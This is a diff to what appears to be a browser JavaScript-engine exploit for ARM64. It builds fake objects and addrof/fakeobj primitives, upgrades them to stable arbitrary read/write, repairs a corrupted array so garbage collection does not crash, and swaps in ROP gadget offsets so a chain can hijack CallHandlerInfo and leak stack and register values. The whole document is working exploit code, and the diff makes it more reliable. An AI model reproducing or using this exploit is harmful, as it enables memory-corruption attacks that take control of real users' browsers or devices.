@@ -553,21 +553,21 @@
         
         // Materialize fake objects
         const fake_rw = create_fakeobj_unstable(fake_rw_obj);
-        let fake_rw_addr = addrof_unstable(fake_rw);
+        // let fake_rw_addr = addrof_unstable(fake_rw);
         
         const fake_victim = create_fakeobj_unstable(fake_bui64_arr_obj);
-        let fake_victim_addr = addrof_unstable(fake_victim);
+        // let fake_victim_addr = addrof_unstable(fake_victim);
         
         const fake_obj_arr = create_fakeobj_unstable(fake_obj_arr_obj);
-        let fake_obj_arr_addr = addrof_unstable(fake_obj_arr);
+        // let fake_obj_arr_addr = addrof_unstable(fake_obj_arr);
         
         const fake_rop = create_fakeobj_unstable(fake_rop_arr_obj);
-        let fake_rop_addr = addrof_unstable(fake_rop);
+        // let fake_rop_addr = addrof_unstable(fake_rop);
         
-        await log("This is the addr of fake_rw materialized : " + toHex(fake_rw_addr));
-        await log("This is the addr of fake_victim materialized : " + toHex(fake_victim_addr));
-        await log("This is the addr of fake_obj_arr materialized : " + toHex(fake_obj_arr_addr));
-        await log("This is the addr of fake_rop materialized : " + toHex(fake_rop_addr));
+        // await log("This is the addr of fake_rw materialized : " + toHex(fake_rw_addr));
+        // await log("This is the addr of fake_victim materialized : " + toHex(fake_victim_addr));
+        // await log("This is the addr of fake_obj_arr materialized : " + toHex(fake_obj_arr_addr));
+        // await log("This is the addr of fake_rop materialized : " + toHex(fake_rop_addr));
         // Now we have OOB, Victim and Obj to make stable primitives
         
         function addrof_compressed(obj) {
@@ -688,10 +688,15 @@
             throw new Error("Could not create stable primitives. Try again.");
         }
         await log("Got stable rw primitive");
-        // throw new Error("Stop for debugging");
+        // Heal the corrupted array: repoint its elements at a real donor
+        // FixedDoubleArray AND shrink its length to match. The original code
+        // only swapped elements, leaving length=512 over a 2-element store;
+        // the GC then reads 512 slots past the store and traces garbage.
+        // This build has 64-bit slots: elements at +0x10, length at +0x18.
         let donor = [0.0, 0.0];
-        let donor_elem = read64(addrof(donor) + 16n);
-        write64( jsarr_addr + 16n, donor_elem);
+        const donor_addr = addrof(donor);
+        write64(jsarr_addr + 16n, read64(donor_addr + 16n));
+        write64(jsarr_addr + 24n, read64(donor_addr + 24n));
 
 
         function get_backing_store(typed_array) {
@@ -822,10 +827,14 @@
         const gadget1 = main_base + 0x0000000002575f6cn;
 
         // 0x0000000000ae4478 : ldp x0, x8, [x21, #0x68] ; mov x1, sp ; blr x8
-        // 0x00000000031896cc : str x1, [x21, #0x10] ; ldr x8, [x0] ; ldr x8, [x8, #0x18] ; blr x8
+        // 0x00000000046463c4 : str x1, [x21, #0x20] ; ldr x8, [x0] ; ldr x8, [x8, #0x18] ; blr x8
+        // NOTE: the original gadget3 (0x31896cc) stores at [x21,#0x10]. With
+        // compression OFF the CallHandlerInfo is 0x20 bytes (js_callback+0x10,
+        // data+0x18), so that store corrupts the fake CHI with the sp value.
+        // This variant stores at +0x20, past the CHI, into free scratch space.
 
         const gadget2 = main_base + 0x0000000000ae4478n;
-        const gadget3 = main_base + 0x00000000031896ccn;
+        const gadget3 = main_base + 0x00000000046463c4n;
         
         // x19 leak -
         // 0x0000000006684ef4 : str x19, [x21, #0x68] ; ldr x8, [x0] ; ldr x8, [x8, #0x18] ; mov x1, x19 ; blr x8
@@ -896,6 +905,7 @@
 
         
         // Overwrite chi to point to fake_chi
+        const orig_chi_tagged = read64(fti_addr + 0x30n);
         write64(fti_addr + 0x30n, fake_chi + 1n);
         
         // Create fake_chi
@@ -911,7 +921,6 @@
         const fgn_map = read64(fgn_addr + 0x00n);
         write64(fake_fgn + 0x00n, fgn_map);
         write64(fake_fgn + 0x08n, gadget1);
-        
         // Do not make this async unless you know what you are doing
         function call_rop(address, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
             const x21_leak = fake_chi_full + 0x1n;
@@ -953,14 +962,14 @@
 
             // -- sp leak --------------------------------------------------
             // gadget2: ldp x0, x8, [x21, #0x68] ; mov x1, sp ; blr x8
-            // gadget3: str x1, [x21, #0x10] ; ldr x8, [x0] ; ldr x8, [x8, #0x18] ; blr x8
+            // gadget3: str x1, [x21, #0x20] ; ldr x8, [x0] ; ldr x8, [x8, #0x18] ; blr x8
             dispatch_callback(gadget2);
             write64(x21_leak + 0x68n, fake_chi_full + 0x100n);
             write64(x21_leak + 0x70n, gadget3);
             write64(fake_chi_full + 0x100n, fake_chi_full + 0x120n);
             write64(fake_chi_full + 0x138n, rop_epilogue);
             func.callable.apply(func, zeroArray)
-            const sp_leak = read64(x21_leak + 0x10n);
+            const sp_leak = read64(x21_leak + 0x20n);
             const x29_leak = sp_leak + 0x200n;
 
             // -- x23-x28 leak (via dump chain) ---------------------------
